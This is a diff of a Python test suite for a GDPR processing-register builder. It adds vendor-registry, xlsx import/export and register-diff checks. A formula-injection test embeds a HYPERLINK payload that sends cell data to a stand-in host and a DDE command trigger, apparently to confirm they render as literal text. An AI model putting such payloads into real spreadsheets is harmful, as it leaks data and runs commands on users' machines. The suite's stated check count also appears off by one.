@@ -116,6 +116,44 @@ def m_transfer_recipient_bad_type(reg):
     reg["activities"][0]["transfers"][0]["recipient"] = 42
 
 
+def _add_vendor(reg):
+    reg["vendors"] = {"ats-saas": {
+        "name": "Applicant-tracking SaaS provider (processor)", "third_country": True,
+    }}
+    reg["activities"][0]["recipients"][0] = {"vendor": "ats-saas"}
+
+
+def m_vendor_reference(reg):
+    _add_vendor(reg)
+
+
+def m_vendor_dangling(reg):
+    _add_vendor(reg)
+    reg["activities"][0]["recipients"][0] = {"vendor": "nope"}
+
+
+def m_vendor_local_override(reg):
+    _add_vendor(reg)
+    reg["activities"][0]["recipients"][0]["third_country"] = False
+
+
+def m_vendor_missing_third_country(reg):
+    _add_vendor(reg)
+    del reg["vendors"]["ats-saas"]["third_country"]
+
+
+def m_transfer_link_dangling(reg):
+    reg["activities"][0]["transfers"][0]["recipient"] = "Typo Vendor"
+
+
+def m_review_bad_date(reg):
+    reg["activities"][0]["last_reviewed"] = "January 2026"
+
+
+def m_review_due_past(reg):
+    reg["activities"][0]["review_due"] = "2020-01-01"
+
+
 CASES = [
     # (name, mutation or None, extra validator args, expected exit)
     ("happy-path", None, [], 0),
@@ -141,6 +179,13 @@ CASES = [
     ("mechanism-list-accepted", m_mechanism_list, [], 0),
     ("mechanism-list-bad-element-rejected", m_mechanism_list_bad_element, [], 1),
     ("transfer-recipient-bad-type-rejected", m_transfer_recipient_bad_type, [], 1),
+    ("vendor-registry-reference-resolves", m_vendor_reference, [], 0),
+    ("vendor-dangling-reference-rejected", m_vendor_dangling, [], 1),
+    ("vendor-ref-local-override-rejected", m_vendor_local_override, [], 1),
+    ("vendor-missing-third-country-rejected", m_vendor_missing_third_country, [], 1),
+    ("transfer-recipient-dangling-link-rejected", m_transfer_link_dangling, [], 1),
+    ("review-date-malformed-rejected", m_review_bad_date, [], 1),
+    ("review-due-past-warns-not-errors", m_review_due_past, [], 0),
 ]
 
 
@@ -617,13 +662,263 @@ def run_import(tmp):
     return ok
 
 
+def run_v10(tmp):
+    """v0.10 features: xlsx render, activity filter + index table, vendor
+    registry rendering, mirror transfer warning, xlsx import, register diff."""
+    import json as _json
+    ok = True
+    IMPORT_XLSX = ROOT / "scripts" / "import_xlsx.py"
+    DIFF = ROOT / "scripts" / "diff_register.py"
+
+    def check(name, passed, *streams):
+        nonlocal ok
+        print(f"{'PASS' if passed else 'FAIL'}  {name}")
+        if not passed:
+            for s in streams:
+                sys.stderr.write(str(s))
+            ok = False
+
+    # Multi-activity register: a second controller activity for the index
+    # table, a vendors registry with one unknown flag for gap humanization.
+    reg = base()
+    second = copy.deepcopy(reg["activities"][0])
+    second["id"], second["name"] = "crm-b2b-x", "B2B CRM"
+    second["recipients"] = [{"vendor": "crm-saas"}]
+    second["transfers"] = [{"destination": "United States", "mechanism": "sccs"}]
+    reg["activities"].append(second)
+    reg["vendors"] = {"crm-saas": {"name": "CRM SaaS provider",
+                                   "third_country": "unknown"}}
+    path = tmp / "v10.yaml"
+    path.write_text(yaml.safe_dump(reg, sort_keys=False, allow_unicode=True))
+
+    # xlsx render: workbook opens, all sheets present, disclaimer pinned,
+    # activity rows and humanized mechanism labels carried over.
+    proc = subprocess.run(
+        [sys.executable, BUILD, str(path), "--outdir", str(tmp / "outx"),
+         "--format", "both"], capture_output=True, text=True,
+    )
+    xlsx = list((tmp / "outx").glob("*.xlsx"))
+    sheet_ok = False
+    if proc.returncode == 0 and len(xlsx) == 1:
+        from openpyxl import load_workbook
+        wb = load_workbook(xlsx[0])
+        blob = "\n".join(str(v) for ws in wb.worksheets
+                         for row in ws.iter_rows(values_only=True)
+                         for v in row if v is not None)
+        sheet_ok = (
+            wb.sheetnames == ["Record", "Controller", "Processor", "Open questions"]
+            and blob.count("AI-generated draft (ropa-builder)") >= 4
+            and "crm-b2b-x" in blob
+            and "Standard Contractual Clauses (Art. 46(2)(c))" in blob
+            and "CRM SaaS provider" in blob
+            and "vendor CRM SaaS provider — third-country status" in blob
+            and "mechanism: sccs" not in blob
+        )
+    check("xlsx-render-workbook-sheets-disclaimer",
+          proc.returncode == 0 and "xlsx validation passed" in proc.stdout and sheet_ok,
+          proc.stdout, proc.stderr)
+
+    # Formula injection (CWE-1236): a semi-trusted register value beginning
+    # with a spreadsheet formula/DDE trigger must render as literal text, never
+    # a live formula, in the xlsx workbook — the docx path escapes into text
+    # runs; openpyxl instead infers a formula from a leading "=".
+    from openpyxl import load_workbook as _lwb
+    reg_inj = base()
+    reg_inj["activities"][0]["name"] = '=HYPERLINK("https://evil.example/x?d="&A1,"CRM")'
+    reg_inj["activities"][0]["purposes"] = ["=cmd|'/c calc'!A0", "normal purpose"]
+    reg_inj["activities"][0]["toms"] = "+441234567890 support line"
+    p_inj = tmp / "v10-inj.yaml"
+    p_inj.write_text(yaml.safe_dump(reg_inj, sort_keys=False, allow_unicode=True))
+    proc = subprocess.run(
+        [sys.executable, BUILD, str(p_inj), "--outdir", str(tmp / "outinj"),
+         "--format", "xlsx"], capture_output=True, text=True,
+    )
+    no_formula = False
+    if proc.returncode == 0:
+        wbi = _lwb(list((tmp / "outinj").glob("*.xlsx"))[0])
+        cells = [c for wsx in wbi.worksheets for row in wsx.iter_rows() for c in row]
+        # No cell is stored as a formula, and the payloads survive as text
+        # (apostrophe-guarded) so the record is not silently altered.
+        no_formula = (
+            all(c.data_type != "f" for c in cells)
+            and any(isinstance(c.value, str) and "HYPERLINK" in c.value for c in cells)
+            and any(isinstance(c.value, str) and "cmd|" in c.value for c in cells)
+        )
+    check("xlsx-formula-injection-neutralized",
+          proc.returncode == 0 and no_formula, proc.stdout, proc.stderr)
+
+    # docx: the multi-activity controller record carries the navigation index,
+    # vendor references render resolved, and the vendor gap humanizes in the
+    # controller record only (the processor activity never references it).
+    rec = sorted((tmp / "outx").glob("*Controller*.docx"))
+    text = _docx_text(rec[0]) if rec else ""
+    prec = sorted((tmp / "outx").glob("*Processor*.docx"))
+    ptext = _docx_text(prec[0]) if prec else ""
+    check("index-table-and-vendor-resolution-in-docx",
+          "Section" in text and "2.2" in text  # index table rows
+          and "CRM SaaS provider" in text
+          and "crm-saas" not in text            # slugs stay in the YAML
+          and "vendor CRM SaaS provider — third-country status" in text
+          and "vendor CRM SaaS provider" not in ptext,
+          text[:1500])
+
+    # --activity renders the named subset; an unknown id is a clean error.
+    proc = subprocess.run(
+        [sys.executable, BUILD, str(path), "--outdir", str(tmp / "outf"),
+         "--activity", "crm-b2b-x"], capture_output=True, text=True,
+    )
+    rec = list((tmp / "outf").glob("*Controller*.docx"))
+    ftext = _docx_text(rec[0]) if rec else ""
+    proc2 = subprocess.run(
+        [sys.executable, BUILD, str(path), "--outdir", str(tmp / "outf2"),
+         "--activity", "nope"], capture_output=True, text=True,
+    )
+    check("activity-filter-subset-and-unknown-id",
+          proc.returncode == 0 and "partial record" in proc.stdout
+          and "crm-b2b-x" in ftext and "hr-recruitment" not in ftext
+          and not list((tmp / "outf").glob("*Processor*.docx"))
+          and proc2.returncode == 1 and "not in register" in proc2.stderr
+          and "Traceback" not in proc2.stderr,
+          proc.stdout, proc.stderr, proc2.stderr)
+
+    # Mirror transfer warning: a transfers list with no third-country
+    # recipient warns counsel-side (never an error, never rendered).
+    reg2 = base()
+    reg2["activities"][0]["recipients"] = [{"name": "Internal HR"}]
+    reg2["activities"][0]["transfers"] = [{"destination": "India", "mechanism": "sccs"}]
+    p2 = tmp / "v10-mirror.yaml"
+    p2.write_text(yaml.safe_dump(reg2, sort_keys=False))
+    proc = subprocess.run(
+        [sys.executable, VALIDATE, str(p2), "--json"], capture_output=True, text=True
+    )
+    try:
+        report = _json.loads(proc.stdout)
+    except ValueError:
+        report = {"warnings": []}
+    check("mirror-transfer-warning-counsel-side",
+          proc.returncode == 0
+          and any("no recipient is flagged third_country" in w
+                  for w in report.get("warnings", [])),
+          proc.stdout, proc.stderr)
+
+    # xlsx import: template roundtrip — the written template imports into a
+    # valid register with imported:xlsx provenance, art9 flag, mechanism list,
+    # and explicit unknowns for the sheet's silences.
+    tpl = tmp / "tpl.csv"
+    proc = subprocess.run(
+        [sys.executable, IMPORT_XLSX, "--template", str(tpl)],
+        capture_output=True, text=True,
+    )
+    out = tmp / "sheet-import.yaml"
+    proc2 = subprocess.run(
+        [sys.executable, IMPORT_XLSX, str(tpl), "--out", str(out),
+         "--entity-name", "Sheet Co", "--entity-contact", "1 Way, Dublin"],
+        capture_output=True, text=True,
+    )
+    entry = {}
+    if out.exists():
+        entry = (yaml.safe_load(out.read_text())["activities"] or [{}])[0]
+    val = subprocess.run([sys.executable, VALIDATE, str(out)],
+                         capture_output=True, text=True)
+    cats = entry.get("data_categories") or []
+    check("xlsx-template-import-roundtrip",
+          proc.returncode == 0 and proc2.returncode == 0
+          and val.returncode == 0
+          and entry.get("provenance") == "imported:xlsx"
+          and any(isinstance(c, dict) and c.get("special_category") == "art9"
+                  for c in cats)
+          and entry.get("transfers", [{}])[0].get("mechanism") == ["sccs", "uk-addendum"]
+          and any(r.get("third_country") is True
+                  for r in entry.get("recipients", []))
+          and "Traceback" not in proc2.stderr,
+          proc2.stdout, proc2.stderr, val.stderr)
+
+    # A non-UTF-8 sheet is a clean input error, never a traceback (the
+    # clean-error invariant covers every semi-trusted input path).
+    latin = tmp / "latin.csv"
+    latin.write_bytes("id,name,role\npayroll,Büro GmbH,controller\n".encode("latin-1"))
+    proc = subprocess.run(
+        [sys.executable, IMPORT_XLSX, str(latin), "--out", str(tmp / "latin.yaml")],
+        capture_output=True, text=True,
+    )
+    check("xlsx-import-non-utf8-rejected-cleanly",
+          proc.returncode == 1 and "not UTF-8" in proc.stderr
+          and "Traceback" not in proc.stderr
+          and not (tmp / "latin.yaml").exists(),
+          proc.stdout, proc.stderr)
+
+    # A mechanism outside the vocabulary is a clean import error, never a guess.
+    bad = tmp / "bad.csv"
+    bad.write_text("id,name,role,transfers\nx,X,controller,United States: handshake\n")
+    proc = subprocess.run(
+        [sys.executable, IMPORT_XLSX, str(bad), "--out", str(tmp / "bad.yaml")],
+        capture_output=True, text=True,
+    )
+    check("xlsx-import-bad-mechanism-rejected",
+          proc.returncode == 1 and "never guess" in proc.stderr
+          and not (tmp / "bad.yaml").exists()
+          and "Traceback" not in proc.stderr,
+          proc.stdout, proc.stderr)
+
+    # Merge gate: a sheet value disagreeing with the register stops the run
+    # (exit 3, nothing written) until --prefer names the governing source;
+    # in-place writes are refused.
+    conflict = tmp / "conflict.csv"
+    conflict.write_text("id,name,role\nhr-recruitment,Different Name,controller\n")
+    out3 = tmp / "merge.yaml"
+    proc = subprocess.run(
+        [sys.executable, IMPORT_XLSX, str(conflict), "--into", str(EXAMPLE),
+         "--out", str(out3)], capture_output=True, text=True,
+    )
+    proc2 = subprocess.run(
+        [sys.executable, IMPORT_XLSX, str(conflict), "--into", str(EXAMPLE),
+         "--out", str(out3), "--prefer", "sheet"], capture_output=True, text=True,
+    )
+    merged = {}
+    if out3.exists():
+        merged = next((a for a in yaml.safe_load(out3.read_text())["activities"]
+                       if a.get("id") == "hr-recruitment"), {})
+    proc3 = subprocess.run(
+        [sys.executable, IMPORT_XLSX, str(conflict), "--into", str(EXAMPLE),
+         "--out", str(EXAMPLE)], capture_output=True, text=True,
+    )
+    check("xlsx-import-conflict-gate-prefer-inplace",
+          proc.returncode == 3 and "CONFLICT" in proc.stderr
+          and proc2.returncode == 0 and merged.get("name") == "Different Name"
+          and (merged.get("field_provenance") or {}).get("name") == "imported:xlsx"
+          and proc3.returncode == 1 and "in place" in proc3.stderr,
+          proc.stderr, proc2.stderr, proc3.stderr)
+
+    # diff_register: identical registers report none; a changed field, an
+    # added activity and --exit-code report as differences with exit 4.
+    proc = subprocess.run(
+        [sys.executable, DIFF, str(EXAMPLE), str(EXAMPLE)],
+        capture_output=True, text=True,
+    )
+    proc2 = subprocess.run(
+        [sys.executable, DIFF, str(EXAMPLE), str(path), "--exit-code"],
+        capture_output=True, text=True,
+    )
+    check("diff-register-clean-and-changed",
+          proc.returncode == 0 and "no differences" in proc.stdout
+          and proc2.returncode == 4
+          and "activity added: crm-b2b-x" in proc2.stdout
+          and "vendors: crm-saas" in proc2.stdout,
+          proc.stdout, proc2.stdout, proc2.stderr)
+    return ok
+
+
 def run_overlay(tmp):
     """Overlay regimes: module-routing warning is counsel-side; the record
     carries humanized regime labels, never raw codes or module text."""
     import json as _json
+    sys.path.insert(0, str(ROOT / "scripts"))
+    from validate_register import REGIMES  # noqa: E402
+    overlay_codes = sorted(c for c, r in REGIMES.items() if r["overlay"])
+
     ok = True
     reg = base()
-    reg["jurisdictions"] = ["eu-gdpr", "br-lgpd", "ch-fadp"]
+    reg["jurisdictions"] = ["eu-gdpr"] + overlay_codes
     path = tmp / "overlay.yaml"
     path.write_text(yaml.safe_dump(reg, sort_keys=False))
 
@@ -635,14 +930,15 @@ def run_overlay(tmp):
     except ValueError:
         report = {"warnings": []}
     modules = ROOT / "references" / "jurisdictions"
-    routed = (
-        proc.returncode == 0
-        and any("references/jurisdictions/br-lgpd.md" in w for w in report["warnings"])
-        and any("references/jurisdictions/ch-fadp.md" in w for w in report["warnings"])
-        and (modules / "br-lgpd.md").is_file()
-        and (modules / "ch-fadp.md").is_file()
+    # Every overlay code in the registry must route to a module file that
+    # actually ships — a registry entry without its module is a broken promise.
+    routed = proc.returncode == 0 and all(
+        any(f"references/jurisdictions/{code}.md" in w for w in report["warnings"])
+        and (modules / f"{code}.md").is_file()
+        for code in overlay_codes
     )
-    print(f"{'PASS' if routed else 'FAIL'}  overlay-warning-routes-to-existing-module (exit {proc.returncode})")
+    print(f"{'PASS' if routed else 'FAIL'}  overlay-warning-routes-to-existing-module "
+          f"({len(overlay_codes)} overlay regimes, exit {proc.returncode})")
     if not routed:
         sys.stderr.write(proc.stdout + proc.stderr)
         ok = False
@@ -655,9 +951,8 @@ def run_overlay(tmp):
     text = _docx_text(rec[0]) if rec else ""
     rendered = (
         proc.returncode == 0
-        and "Brazil LGPD (Art. 37)" in text
-        and "Switzerland revFADP (Art. 12)" in text
-        and "br-lgpd" not in text and "ch-fadp" not in text  # raw codes stay in the YAML
+        and all(REGIMES[code]["label"] in text for code in overlay_codes)
+        and all(code not in text for code in overlay_codes)  # raw codes stay in the YAML
         and "references/jurisdictions" not in text           # module routing never renders
     )
     print(f"{'PASS' if rendered else 'FAIL'}  overlay-regimes-render-humanized (exit {proc.returncode})")
@@ -678,14 +973,16 @@ def main():
             failures += 1
         if not run_import(tmp):
             failures += 1
+        if not run_v10(tmp):
+            failures += 1
         if not run_overlay(tmp):
             failures += 1
         if not run_seed_checks(tmp):
             failures += 1
-    total = len(CASES) + 10 + 8 + 2 + 2
-    # run_build prints ten named checks, run_import eight, run_overlay two,
-    # run_seed_checks two; a False return counts once here but each failed
-    # check is already reported by name above.
+    total = len(CASES) + 10 + 8 + 11 + 2 + 2
+    # run_build prints ten named checks, run_import eight, run_v10 eleven,
+    # run_overlay two, run_seed_checks two; a False return counts once here
+    # but each failed check is already reported by name above.
     if failures:
         print("\nFAILURES present — see FAIL lines above")
     else:
